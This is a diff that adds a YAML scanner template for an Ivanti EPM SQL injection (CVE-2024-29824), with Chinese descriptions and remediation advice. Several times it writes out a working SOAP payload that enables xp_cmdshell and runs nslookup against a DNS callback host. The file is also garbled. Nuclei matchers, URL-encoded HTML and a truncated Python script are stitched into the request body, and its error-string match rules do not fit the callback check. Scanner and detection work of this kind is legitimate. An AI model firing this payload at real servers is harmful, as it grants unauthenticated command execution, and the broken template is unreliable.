@@ -1,0 +1,168 @@
+Id:
+VulnIde: 'vuln-Tss-5290'
+Name: 'Ivanti-EPM存在SQL注入漏洞(CVE-2024-29824)'
+CVEId: 'CVE-2024-29824'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/WSStatusEvents/EventHandler.asmx'
+    Headers: |-
+      Content-Type: application/soap+xml
+    PostData: |-
+      <?xml version="1.0" encoding="utf-8"?>
+      <soap12:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap12="http://www.w3.org/2003/05/soap-envelope">
+      <soap12:Body>
+      <UpdateStatusEvents xmlns="http://tempuri.org/">
+      <deviceID>string</deviceID>
+      <actions>
+      <Action name="string" code="0" date="0" type="96" user="string" configguid="string" location="string">
+      <status>GoodApp=1|md5='; EXEC sp_configure 'show advanced options', 1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; EXEC xp_cmdshell 'nslookup {{interactsh-url}}'--</status>
+      </Action>
+      </actions>
+      </UpdateStatusEvents>
+      </soap12:Body>
+      </soap12:Envelope>
+      matchers-condition: and
+      matchers:
+      - type: word
+      part: header
+      words:
+      - 'application/soap+xml'
+      - type: word
+      part: interactsh_protocol # Confirms the DNS Interaction
+      words:
+      - "dns"
+      - type: status
+      status:
+      - 200
+      %3C/pre%3E
+      %3Ch3%3Epython脚本%3C/h3%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eimport argparse
+      import requests
+      import urllib3
+      import sys
+      from requests.exceptions import ReadTimeout
+      urllib3.disable_warnings()
+      XML_PAYLOAD = """<?xml version="1.0" encoding="utf-8"?>
+      <soap12:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap12="http://www.w3.org/2003/05/soap-envelope">
+      <soap12:Body>
+      <UpdateStatusEvents xmlns="http://tempuri.org/">
+      <deviceID>string</deviceID>
+      <actions>
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Ivanti-EPM存在SQL注入漏洞(CVE-2024-29824)
+  
+  【复现要点（语料节选）】
+  %3Ch2%3EIvanti-EPM存在SQL注入漏洞(CVE-2024-29824)%3C/h2%3E
+  %3Cp%3EIvanti EPM 2022 SU5 及之前版本存在SQL注入漏洞，该漏洞源于核心服务器中存在 SQL注入漏洞，允许同一网络内的未经身份验证的攻击者执行任意代码。%3C/p%3E
+  %3Ch2%3Epoc%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /WSStatusEvents/EventHandler.asmx HTTP/1.1
+  Host: 
+  Content-Type: application/soap+xml
+  <?xml version="1.0" encoding="utf-8"?>
+   <soap12:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap12="http://www.w3.org/2003/05/soap-envelope">
+   <soap12:Body>
+   <UpdateStatusEvents xmlns="http://tempuri.org/">
+   <deviceID>string</deviceID>
+   <actions>
+   <Action name="string" code="0" date="0" type="96" user="string" configguid="string" location="string">
+   <status>GoodApp=1|md5='; EXEC sp_configure 'show advanced options', 1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; EXEC xp_cmdshell 'nslookup dnslog'--</status>
+   </Action>
+   </actions>
+   </UpdateStatusEvents>
+   </soap12:Body>
+  </soap12:Envelope>
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718541650681966.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718541650850369.png" alt="image"%3E%3C/p%3E
+  %3Ch3
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-8759）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108759
+  https://github.com/horizon3ai/CVE-2024-29824
+  https://nvd.nist.gov/vuln/detail/CVE-2024-29824
+  https://poc.xsssql.com/ueditor/php/upload/image/20240616/1718541650681966.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Ivanti-EPM存在SQL注入漏洞(CVE-2024-29824)
+    Description: |
+      【语料描述】Ivanti-EPM存在SQL注入漏洞(CVE-2024-29824)
+      
+      【复现要点（语料节选）】
+      %3Ch2%3EIvanti-EPM存在SQL注入漏洞(CVE-2024-29824)%3C/h2%3E
+      %3Cp%3EIvanti EPM 2022 SU5 及之前版本存在SQL注入漏洞，该漏洞源于核心服务器中存在 SQL注入漏洞，允许同一网络内的未经身份验证的攻击者执行任意代码。%3C/p%3E
+      %3Ch2%3Epoc%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /WSStatusEvents/EventHandler.asmx HTTP/1.1
+      Host: 
+      Content-Type: application/soap+xml
+      <?xml version="1.0" encoding="utf-8"?>
+       <soap12:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap12="http://www.w3.org/2003/05/soap-envelope">
+       <soap12:Body>
+       <UpdateStatusEvents xmlns="http://tempuri.org/">
+       <deviceID>string</deviceID>
+       <actions>
+       <Action name="string" code="0" date="0" type="96" user="string" configguid="string" location="string">
+       <status>GoodApp=1|md5='; EXEC sp_configure 'show advanced options', 1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; EXEC xp_cmdshell 'nslookup dnslog'--</status>
+       </Action>
+       </actions>
+       </UpdateStatusEvents>
+       </soap12:Body>
+      </soap12:Envelope>
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718541650681966.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718541650850369.png" alt="image"%3E%3C/p%3E
+      %3Ch3
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-8759）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-8759)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-8759). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
